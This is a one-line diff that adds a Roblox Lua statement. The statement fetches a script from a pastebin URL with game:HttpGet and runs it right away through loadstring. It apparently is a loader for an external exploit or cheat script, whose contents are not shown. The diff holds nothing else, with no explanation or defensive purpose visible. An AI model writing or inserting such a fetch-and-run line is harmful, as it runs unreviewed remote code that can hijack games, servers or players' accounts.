@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://pastebin.com/CN2UaijJ", true))()
